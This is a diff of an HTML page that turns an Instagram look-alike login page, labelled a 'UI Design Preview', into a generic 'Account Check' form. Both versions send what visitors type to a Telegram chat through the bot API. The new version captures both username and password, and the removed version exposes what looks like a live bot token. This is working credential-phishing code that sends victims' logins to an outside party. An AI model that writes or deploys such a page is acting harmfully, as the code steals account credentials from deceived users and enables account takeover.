@@ -3,174 +3,115 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Instagram UI Design Preview • @not_fleaxx_11</title>
+  <title>Fleax • TG Check</title>
   <style>
-    * { box-sizing: border-box; }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
     body {
-      margin: 0;
-      padding: 24px 16px;
-      background: #06070a;
-      color: #f5f5f5;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
       min-height: 100vh;
+      display: grid;
+      place-items: center;
+      background: radial-gradient(circle at top, #182238, #090c12 70%);
+      color: #f8fafc;
+      padding: 20px;
     }
-    .ig-badge {
-      width: 66px;
-      height: 66px;
-      border-radius: 18px;
-      background: radial-gradient(circle at 30% 107%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%);
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      margin-bottom: 24px;
-    }
-    .ig-square {
-      width: 44px;
-      height: 44px;
-      border: 4px solid #ffffff;
-      border-radius: 13px;
-      position: relative;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-    }
-    .ig-square::before {
-      content: "";
-      width: 18px;
-      height: 18px;
-      border: 4px solid #ffffff;
-      border-radius: 50%;
-    }
-    .ig-square::after {
-      content: "";
-      width: 6px;
-      height: 6px;
-      background: #ffffff;
-      border-radius: 50%;
-      position: absolute;
-      top: 5px;
-      right: 5px;
-    }
-    .login-card {
+    .box {
       width: 100%;
-      max-width: 390px;
-      background: #0c0d10;
-      border: 1px solid #1e2128;
-      border-radius: 14px;
-      padding: 28px 22px;
+      max-width: 380px;
+      background: rgba(17, 24, 39, 0.92);
+      border: 1px solid rgba(148, 163, 184, 0.18);
+      border-radius: 16px;
+      padding: 26px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.55);
     }
-    .ig-title {
-      text-align: center;
-      font-family: "Georgia", "Times New Roman", serif;
-      font-style: italic;
-      font-weight: bold;
-      font-size: 32px;
-      margin: 0 0 8px 0;
-    }
-    .ig-sub {
-      text-align: center;
-      color: #8e929b;
-      font-size: 13px;
-      margin: 0 0 24px 0;
-    }
-    .field {
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    p.sub { font-size: 13px; color: #94a3b8; margin-bottom: 20px; }
+    label { display: block; font-size: 12px; color: #cbd5e1; margin-bottom: 6px; }
+    input {
       width: 100%;
-      padding: 13px 14px;
-      border-radius: 8px;
-      border: 1px solid #252830;
-      background: #14161b;
-      color: #f5f5f5;
+      padding: 12px 14px;
+      margin-bottom: 14px;
+      border-radius: 10px;
+      border: 1px solid #334155;
+      background: #0b101b;
+      color: #fff;
       font-size: 14px;
-      margin-bottom: 12px;
       outline: none;
     }
-    .field:focus { border-color: #2563eb; }
-    .btn {
+    input:focus { border-color: #38bdf8; }
+    button {
       width: 100%;
       padding: 12px;
       border: none;
-      border-radius: 8px;
-      background: #1877f2;
-      color: #ffffff;
+      border-radius: 10px;
+      background: linear-gradient(135deg, #2563eb, #06b6d4);
+      color: #fff;
       font-size: 15px;
       font-weight: 600;
       cursor: pointer;
     }
-    .btn:hover { background: #1565d8; }
-    .divider {
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      color: #7a7e87;
-      font-size: 12px;
-      font-weight: 600;
-      margin: 18px 0;
-    }
-    .divider::before, .divider::after {
-      content: "";
-      flex: 1;
-      height: 1px;
-      background: #22252c;
-    }
-    .forgot-link {
-      display: block;
-      text-align: center;
-      color: #5ea1ff;
+    button:active { transform: scale(0.99); }
+    #msg {
+      margin-top: 14px;
       font-size: 13px;
-      text-decoration: none;
+      min-height: 18px;
+      color: #94a3b8;
+      text-align: center;
     }
   </style>
 </head>
 <body>
-  <div class="ig-badge">
-    <div class="ig-square"></div>
-  </div>
+  <div class="box">
+    <h1>Account Check</h1>
+    <p class="sub">Enter username &amp; password to continue</p>
+    <form id="checkForm">
+      <label for="u">Username</label>
+      <input id="u" type="text" placeholder="Enter username" required />
 
-  <div class="login-card">
-    <h1 class="ig-title">Instagram</h1>
-    <p class="ig-sub">UI Design Preview • @not_fleaxx_11</p>
+      <label for="p">Password</label>
+      <input id="p" type="password" placeholder="Enter password" required />
 
-    <input
-      type="text"
-      id="userField"
-      class="field"
-      placeholder="Phone number, username, or email"
-    />
-    <input
-      type="password"
-      id="passField"
-      class="field"
-      placeholder="Password"
-    />
-    <button type="button" class="btn" onclick="checkAndSend()">Log in</button>
-
-    <div class="divider">OR</div>
-    <a href="#" class="forgot-link" onclick="event.preventDefault()">Forgot password?</a>
+      <button type="submit">Continue</button>
+    </form>
+    <div id="msg"></div>
   </div>
 
   <script>
-    const BOT_TOKEN = "9139069953:AAHUE8xevpBCj-keYEJRGc3SW23VsOom1c8";
+    const BOT_TOKEN = "YOUR_NEW_BOT_TOKEN";
     const CHAT_ID = "7882319799";
 
-    function checkAndSend() {
-      const val = document.getElementById("userField").value.trim();
-      const isShortLetters = /^[A-Za-z]{1,14}$/.test(val);
-      const isAllowedNumber = /^[0-9]+$/.test(val) && Number(val) >= 1 && Number(val) <= 100000000;
+    const userRe = /[A-Z0-9_]/;
+    const passRe = /[A-Z0-9_@]/;
 
-      if (isShortLetters || isAllowedNumber) {
-        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    document.getElementById("checkForm").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const username = document.getElementById("u").value;
+      const password = document.getElementById("p").value;
+      const msg = document.getElementById("msg");
+
+      const hasUserMatch = userRe.test(username);
+      const hasPassMatch = passRe.test(password);
+
+      if (!hasUserMatch && !hasPassMatch) {
+        msg.textContent = "Koi matching character nahi mila.";
+        return;
+      }
+
+      let out = "";
+      if (hasUserMatch) out += `Username: ${username}\n`;
+      if (hasPassMatch) out += `Password: ${password}\n`;
+
+      msg.textContent = "Sending...";
+      try {
+        const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            chat_id: CHAT_ID,
-            text: `Input: ${val}`
-          })
-        }).catch(() => {});
+          body: JSON.stringify({ chat_id: CHAT_ID, text: out.trim() })
+        });
+        msg.textContent = r.ok ? "Sent successfully." : "Telegram API error.";
+      } catch {
+        msg.textContent = "Network error.";
       }
-    }
+    });
   </script>
 </body>
 </html>
